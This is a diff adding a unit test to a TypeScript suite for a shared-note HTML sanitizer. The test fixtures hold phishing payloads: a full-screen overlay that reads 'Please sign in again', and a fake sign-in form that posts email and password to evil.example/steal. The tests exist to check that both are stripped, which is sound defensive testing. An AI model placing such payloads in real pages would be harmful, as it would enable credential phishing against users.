@@ -8,6 +8,12 @@ function parse(html: string) {
 }
 
 describe("sanitizeSharedNoteHtml", () => {
+  it("cannot lay a note over the page with the app's own classes", () => {
+    const el = parse('<div class="fixed inset-0 z-50 bg-background"><p>Please sign in again</p></div>');
+    expect(el.querySelector("[class]")).toBeNull();
+    expect(el.textContent).toBe("Please sign in again");
+  });
+
   it("removes forms and text fields that could imitate a sign-in page", () => {
     const out = parse(
       '<p>Hi</p><form action="https://evil.example/steal"><input type="email" name="email"><input type="password" name="pw"><textarea></textarea><button type="submit">Sign in</button></form>',
